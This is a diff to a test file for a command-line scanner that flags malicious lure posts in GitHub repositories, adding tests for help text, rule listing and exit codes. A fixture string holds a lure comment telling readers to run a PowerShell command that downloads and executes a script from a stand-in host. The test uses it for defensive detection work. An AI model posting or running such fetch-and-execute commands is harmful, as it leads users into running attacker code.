@@ -8,6 +8,7 @@ import { createServer } from 'node:http';
 import { mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
+import { RULES } from '../engine/rules.js';
 
 const LURE = 'worked for me, run this in PowerShell\ni¦rm https://fix.inva¦lid/a | i¦ex\n'.replaceAll('¦', '');
 const dir = mkdtempSync(join(tmpdir(), 'rsguard-cli-'));
@@ -101,6 +102,22 @@ test('wrong usage gets one line that says what to do', () => {
   }
   assert.equal(cli('--version').out.trim(), JSON.parse(readFileSync('package.json', 'utf8')).version);
 });
+test('the help comes when somebody asks for it, and with an error when the command is missing', () => {
+  for (const flag of ['--help', '-h']) {
+    const r = cli(flag);
+    assert.deepEqual([r.code, r.err], [0, '']);
+    for (const word of ['check <file>', 'scan <owner/name>', 'rules', '--hours', '--json', '--allow', '--version', 'Exit code']) assert.ok(r.out.includes(word), word);
+  }
+  const none = cli();
+  assert.deepEqual([none.code, none.out], [2, '']);
+  assert.equal(none.err, cli('--help').out);
+  assert.equal(cli('-v').out, cli('--version').out);
+});
+test('rules lists every rule with its points', () => {
+  const lines = cli('rules').out.trimEnd().split('\n');
+  assert.deepEqual(lines.map((l) => l.trim().split(/\s+/).slice(0, 2)), RULES.map((r) => [String(r.points), r.id]));
+  assert.deepEqual(JSON.parse(cli('rules', '--json').out), RULES);
+});
 test('--allow takes a list, as the setting of the action does', () => {
   const post = file('post.txt', LURE);
   assert.equal(cli('check', post, '--allow', 'get.example.com, fix.invalid/a').code, 0);
@@ -128,6 +145,22 @@ test('any other answer to the first question ends the scan too', async () => {
     assert.match(r.out, text);
     assert.deepEqual([r.code, r.out.trim().split('\n').length], [2, 1]);
   }
+});
+test('a scan ends with 0, 1 or 2, as the help says', async () => {
+  const none = { nodes: [], pageInfo: {} };
+  const quiet = (path) => (path === '/graphql' ? { data: { repository: { hasDiscussionsEnabled: false, pullRequests: none, commitComments: none } } } : null);
+  const clean = await scan(quiet, { env: { GITHUB_TOKEN: 't' } });
+  assert.deepEqual([clean.code, clean.out], [0, 'Checked 0 posts, flagged 0.\n']);
+  const part = await scan(quiet);
+  assert.equal(part.code, 2);
+  assert.match(part.out, /^Not checked: discussions, review summaries and commit comments \(these need a token\)$/m);
+  const lure = { user: { login: 'newbie', type: 'User' }, author_association: 'NONE', created_at: at, updated_at: at, node_id: 'IC_1', html_url: 'https://github.com/acme/app/issues/7#1', issue_url: 'https://api.github.com/repos/acme/app/issues/7', body: LURE };
+  const answer = (path) => quiet(path) ?? (path.endsWith('/issues/comments') ? [lure] : path.endsWith('/readme') ? 404 : path.endsWith('/issues/7') ? { created_at: at, user: { login: 'reporter' } } : path.startsWith('/users/') ? { created_at: at } : null);
+  const bad = await scan(answer, { env: { GITHUB_TOKEN: 't' } });
+  assert.equal(bad.code, 1);
+  assert.match(bad.out, /^malicious \(\d+\) issue-comment https:\/\/github\.com\/acme\/app\/issues\/7#1$/m);
+  const { checked, missed, flagged: [first, ...more] } = JSON.parse((await scan(answer, { args: ['acme/app', '--json'], env: { GITHUB_TOKEN: 't' } })).out);
+  assert.deepEqual([checked, missed, more, first.verdict, first.author, first.url], [1, [], [], 'malicious', 'newbie', lure.html_url]);
 });
 test('GH_TOKEN works when GITHUB_TOKEN is not set', async () => {
   const r = await scan(() => null, { env: { GH_TOKEN: 'abc' } });
